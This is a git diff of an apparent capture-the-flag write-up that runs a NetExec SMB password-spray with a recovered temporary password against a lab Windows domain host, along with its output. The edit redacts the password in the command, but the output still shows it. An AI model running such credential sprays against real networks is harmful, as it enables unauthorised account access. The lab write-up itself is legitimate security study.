@@ -235,10 +235,15 @@ cm15qlz4.ch1.pdf  iiqsjim4.h05.pdf  wbnmjycv.gw1.txt
 
 ![contents of wbnmjycv.gw1.txt](<../.gitbook/assets/image (27).png>)
 
+* wbnmjycv.gw1.txt contains a temporary password
 * The password works for `Lily_Oneill`
 
 ```
-└─# nxc smb 10.49.189.100 -u ../users.txt -p 'ResetMe123!' --continue-on-success
+nxc smb 10.49.189.100 -u users.txt -p '<REDACTED>' --continue-on-success
+```
+
+```
+└─# nxc smb 10.49.189.100 -u users.txt -p '<REDACTED>' --continue-on-success
 SMB         10.49.189.100   445    HAYSTACK         [*] Windows 10 / Server 2019 Build 17763 x64 (name:HAYSTACK) (domain:thm.corp) (signing:True) (SMBv1:None) (Null Auth:True)
 SMB         10.49.189.100   445    HAYSTACK         [-] thm.corp\Administrator:ResetMe123! STATUS_ACCOUNT_RESTRICTION
 SMB         10.49.189.100   445    HAYSTACK         [-] thm.corp\Guest:ResetMe123! STATUS_LOGON_FAILURE
